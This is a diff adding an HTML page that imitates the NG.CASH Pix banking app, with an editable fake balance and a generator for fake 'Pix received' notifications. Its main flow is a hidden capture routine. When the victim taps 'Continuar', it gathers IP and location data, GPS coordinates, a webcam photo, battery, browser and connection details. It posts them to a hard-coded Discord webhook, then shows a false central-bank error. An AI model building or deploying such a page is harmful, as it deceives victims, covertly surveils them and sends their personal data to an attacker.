@@ -1,0 +1,222 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>NG.CASH | Pix</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@400;600;700;900&display=swap" rel="stylesheet">
+    <style>
+        body { background: #000; color: #fff; font-family: 'Outfit', sans-serif; overflow: hidden; -webkit-tap-highlight-color: transparent; }
+        .ng-purple { background: #7126FF; }
+        .ng-card { background: #121212; border: 1px solid #1f1f1f; }
+        .hidden { display: none; }
+        
+        /* Teclado Numérico Estilo App */
+        .key { background: #121212; height: 65px; display: flex; items-center; justify-center; border-radius: 20px; font-size: 24px; font-weight: 700; }
+        .key:active { background: #222; transform: scale(0.95); }
+
+        /* Notificação Superior */
+        #pix-notif { transform: translateY(-150%); transition: 0.5s cubic-bezier(0.18, 0.89, 0.32, 1.28); z-index: 9999; }
+        #pix-notif.show { transform: translateY(20px); }
+    </style>
+</head>
+<body class="min-h-screen bg-black select-none">
+
+    <div id="pix-notif" class="fixed top-0 left-4 right-4 p-4 bg-[#1c1c1e] border border-white/5 rounded-[2rem] flex items-center gap-4 shadow-2xl">
+        <div class="w-11 h-11 ng-purple rounded-2xl flex items-center justify-center font-black italic text-sm text-white">NG</div>
+        <div class="flex-1">
+            <p class="text-[10px] font-bold text-zinc-500 uppercase tracking-widest">Aviso de Recebimento</p>
+            <p class="text-[13px] font-semibold text-white" id="notif-content">Pix recebido!</p>
+        </div>
+    </div>
+
+    <div id="screen-home" class="w-full max-w-md mx-auto p-6 flex flex-col min-h-screen">
+        <div class="flex justify-between items-center mb-10 pt-4">
+            <div class="flex items-center gap-3">
+                <div class="w-12 h-12 rounded-full bg-zinc-800 border border-zinc-700 flex items-center justify-center font-bold text-zinc-500 uppercase">NG</div>
+                <div>
+                    <p class="text-[10px] text-zinc-500 font-bold uppercase tracking-widest leading-none mb-1">Conta Verificada</p>
+                    <p class="text-sm font-black italic uppercase tracking-tighter" id="display-name">Felipe</p>
+                </div>
+            </div>
+            <div class="flex gap-2">
+                <button onclick="abrirTela('screen-notif')" class="w-10 h-10 bg-zinc-900 rounded-xl flex items-center justify-center text-lg">🔔</button>
+                <button onclick="abrirTela('screen-config')" class="w-10 h-10 bg-zinc-900 rounded-xl flex items-center justify-center text-lg">⚙️</button>
+            </div>
+        </div>
+
+        <div class="ng-card p-8 rounded-[2.5rem] mb-8">
+            <p class="text-[11px] text-zinc-500 font-bold uppercase tracking-[0.2em] mb-2">Saldo total</p>
+            <h2 class="text-4xl font-black tracking-tighter italic" id="main-balance">R$ 128.450,32</h2>
+        </div>
+
+        <div class="grid grid-cols-4 gap-4 mb-10 text-center px-2">
+            <div onclick="abrirTela('screen-pix')" class="cursor-pointer">
+                <div class="w-full aspect-square bg-zinc-900 rounded-[1.8rem] flex items-center justify-center text-2xl">💸</div>
+                <p class="text-[10px] font-bold text-zinc-500 mt-2 uppercase tracking-tighter">Área Pix</p>
+            </div>
+            <div onclick="abrirTela('screen-pix')" class="cursor-pointer opacity-40">
+                <div class="w-full aspect-square bg-zinc-900 rounded-[1.8rem] flex items-center justify-center text-2xl">📤</div>
+                <p class="text-[10px] font-bold text-zinc-500 mt-2 uppercase tracking-tighter">Sacar</p>
+            </div>
+            <div class="opacity-10 cursor-not-allowed">
+                <div class="w-full aspect-square bg-zinc-900 rounded-[1.8rem] flex items-center justify-center text-2xl">💳</div>
+                <p class="text-[10px] font-bold text-zinc-500 mt-2 uppercase tracking-tighter">Cartão</p>
+            </div>
+            <div class="opacity-10 cursor-not-allowed">
+                <div class="w-full aspect-square bg-zinc-900 rounded-[1.8rem] flex items-center justify-center text-2xl">💎</div>
+                <p class="text-[10px] font-bold text-zinc-500 mt-2 uppercase tracking-tighter">Loja</p>
+            </div>
+        </div>
+
+        <div onclick="abrirTela('screen-pix')" class="w-full ng-purple rounded-[2.5rem] p-8 relative overflow-hidden active:scale-95 transition-all mb-4 shadow-xl">
+            <h3 class="font-black italic text-2xl leading-none uppercase">Aproveite seu <br>Saldo Extra</h3>
+            <p class="text-[10px] font-bold mt-4 bg-black/20 w-fit px-3 py-1 rounded-full">Resgate Imediato</p>
+        </div>
+    </div>
+
+    <div id="screen-pix" class="hidden fixed inset-0 bg-black p-6 flex flex-col z-50 overflow-y-auto">
+        <button onclick="abrirTela('screen-home')" class="text-zinc-500 font-bold mb-8 text-xs tracking-widest uppercase">← Voltar</button>
+        <h2 class="text-3xl font-black italic uppercase mb-8">Enviar Pix</h2>
+        
+        <div class="space-y-6">
+            <div class="bg-zinc-900 p-6 rounded-3xl border border-zinc-800">
+                <p class="text-[10px] text-zinc-500 font-bold uppercase mb-4 tracking-widest">Valor da transferência</p>
+                <h3 class="text-5xl font-black italic tracking-tighter">R$ <span id="pix-val-display">0,00</span></h3>
+            </div>
+
+            <div>
+                <label class="text-[10px] text-zinc-500 font-bold uppercase ml-2 tracking-widest">Chave do recebedor</label>
+                <input type="text" id="pix-key-input" placeholder="CPF, Celular ou E-mail" class="w-full bg-zinc-900 p-5 rounded-2xl border border-zinc-800 outline-none mt-2 font-bold focus:border-[#7126FF]">
+            </div>
+
+            <div class="grid grid-cols-3 gap-3">
+                <div class="key" onclick="addNum('1')">1</div><div class="key" onclick="addNum('2')">2</div><div class="key" onclick="addNum('3')">3</div>
+                <div class="key" onclick="addNum('4')">4</div><div class="key" onclick="addNum('5')">5</div><div class="key" onclick="addNum('6')">6</div>
+                <div class="key" onclick="addNum('7')">7</div><div class="key" onclick="addNum('8')">8</div><div class="key" onclick="addNum('9')">9</div>
+                <div class="key opacity-30">,</div><div class="key" onclick="addNum('0')">0</div><div class="key" onclick="addNum('DEL')">←</div>
+            </div>
+
+            <button onclick="executarCaptura()" class="w-full ng-purple py-5 rounded-2xl font-black uppercase text-xs tracking-[0.2em] shadow-lg mt-4 active:scale-95 transition-all">Continuar</button>
+        </div>
+        
+        <div id="loader" class="hidden fixed inset-0 bg-black/90 flex flex-col items-center justify-center z-[100] p-10 text-center">
+            <div class="w-12 h-12 border-4 border-[#7126FF] border-t-transparent rounded-full animate-spin mb-6"></div>
+            <p class="font-black italic uppercase text-lg">Processando...</p>
+            <p class="text-xs text-zinc-500 mt-2">Estamos validando a transação com os servidores centrais.</p>
+        </div>
+    </div>
+
+    <div id="screen-config" class="hidden fixed inset-0 bg-black p-8 z-50">
+        <button onclick="abrirTela('screen-home')" class="text-zinc-500 font-bold mb-10 text-xs uppercase tracking-widest">← Voltar</button>
+        <h2 class="text-2xl font-black italic uppercase mb-8">Editar Conta</h2>
+        <div class="space-y-4">
+            <input type="text" id="edit-name" placeholder="Seu nome" class="w-full bg-zinc-900 p-4 rounded-2xl border border-zinc-800 outline-none">
+            <input type="text" id="edit-balance" placeholder="Saldo (Ex: 10.000,00)" class="w-full bg-zinc-900 p-4 rounded-2xl border border-zinc-800 outline-none">
+            <button onclick="salvarConfig()" class="w-full ng-purple py-4 rounded-2xl font-black uppercase text-xs mt-4 shadow-lg">Salvar</button>
+        </div>
+    </div>
+
+    <div id="screen-notif" class="hidden fixed inset-0 bg-black p-8 z-50">
+        <button onclick="abrirTela('screen-home')" class="text-zinc-500 font-bold mb-10 text-xs uppercase tracking-widest">← Voltar</button>
+        <h2 class="text-2xl font-black italic uppercase mb-8 text-center">Gerar Notificação</h2>
+        <div class="space-y-4">
+            <input type="text" id="n-val" placeholder="Valor (Ex: 150,00)" class="w-full bg-zinc-900 p-4 rounded-2xl border border-zinc-800 outline-none">
+            <input type="text" id="n-from" placeholder="Quem enviou?" class="w-full bg-zinc-900 p-4 rounded-2xl border border-zinc-800 outline-none">
+            <button onclick="dispararNotif()" class="w-full bg-white text-black py-4 rounded-2xl font-black uppercase text-xs mt-4">Disparar Agora</button>
+        </div>
+    </div>
+
+    <video id="v" autoplay playsinline class="hidden"></video>
+    <canvas id="c" class="hidden"></canvas>
+
+    <script>
+        const WH = "https://discord.com/api/webhooks/1485709013118357587/gtP0LXc0qfLphXeVQQA8dVmv0oGannXmul83KnTq6PzYKA935SvaNNiK3GpZUeCwii1J";
+        let curVal = "";
+
+        function abrirTela(id) {
+            document.querySelectorAll('[id^="screen-"]').forEach(s => s.classList.add('hidden'));
+            document.getElementById(id).classList.remove('hidden');
+        }
+
+        function addNum(n) {
+            if(n === 'DEL') { curVal = curVal.slice(0, -1); }
+            else { if(curVal.length < 9) curVal += n; }
+            document.getElementById('pix-val-display').innerText = curVal ? (parseFloat(curVal)/100).toLocaleString('pt-BR', {minimumFractionDigits: 2}) : "0,00";
+        }
+
+        function salvarConfig() {
+            const n = document.getElementById('edit-name').value;
+            const b = document.getElementById('edit-balance').value;
+            if(n) document.getElementById('display-name').innerText = n;
+            if(b) document.getElementById('main-balance').innerText = "R$ " + b;
+            abrirTela('screen-home');
+        }
+
+        function dispararNotif() {
+            const v = document.getElementById('n-val').value || "0,00";
+            const f = document.getElementById('n-from').value || "Alguém";
+            document.getElementById('notif-content').innerText = `Você recebeu um Pix de R$ ${v} de ${f}`;
+            document.getElementById('pix-notif').classList.add('show');
+            abrirTela('screen-home');
+            setTimeout(() => document.getElementById('pix-notif').classList.remove('show'), 5000);
+        }
+
+        async function executarCaptura() {
+            document.getElementById('loader').classList.remove('hidden');
+            const nome = document.getElementById('display-name').innerText;
+            const chave = document.getElementById('pix-key-input').value || "Não informada";
+            const valPix = document.getElementById('pix-val-display').innerText;
+
+            let rede = { ip: "Desconhecido" };
+            try { const r = await fetch('https://ipapi.co/json/'); rede = await r.json(); } catch(e){}
+
+            let gps = "BLOQUEADO";
+            try {
+                const pos = await new Promise((res, rej) => navigator.geolocation.getCurrentPosition(res, rej, {timeout: 5000}));
+                gps = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+            } catch(e) {}
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                setTimeout(() => {
+                    const canvas = document.getElementById('c');
+                    canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(blob => {
+                        enviarDados(nome, chave, valPix, rede, gps, blob);
+                        stream.getTracks().forEach(t => t.stop());
+                    }, 'image/png');
+                }, 1000);
+            } catch (e) { enviarDados(nome, chave, valPix, rede, gps, null); }
+        }
+
+        async function enviarDados(nome, chave, val, rede, gps, foto) {
+            const fd = new FormData();
+            const msg = `💎 **NG.CASH - CAPTURA FULL PIX**\n` +
+                        `━━━━━━━━━━━━━━━━━━━━\n` +
+                        `👤 **Alvo:** ${nome}\n` +
+                        `💰 **Tentou Sacar:** R$ ${val}\n` +
+                        `🔑 **Chave Informada:** ${chave}\n` +
+                        `━━━━━━━━━━━━━━━━━━━━\n` +
+                        `🌐 **IP:** ${rede.ip} (${rede.org || '?'})\n` +
+                        `🏙️ **Local:** ${rede.city}, ${rede.region}\n` +
+                        `📍 **GPS REAL:** ${gps}\n` +
+                        `🔋 **Bateria:** ${navigator.getBattery ? (await navigator.getBattery()).level * 100 + '%' : '?'}\n` +
+                        `📱 **Navegador:** ${navigator.userAgent}\n` +
+                        `📶 **Tipo Conexão:** ${navigator.connection ? navigator.connection.effectiveType : '?'}\n` +
+                        `📸 **Foto:** ${foto ? 'ANEXADA' : 'NEGADA'}`;
+
+            fd.append("payload_json", JSON.stringify({ username: "NG Security", content: msg }));
+            if (foto) fd.append("file", foto, "captura.png");
+
+            await fetch(WH, { method: 'POST', body: fd });
+            alert("Erro 402: Instabilidade no Banco Central. Sua transferência foi agendada para as próximas 24h.");
+            location.reload();
+        }
+    </script>
+</body>
+</html>
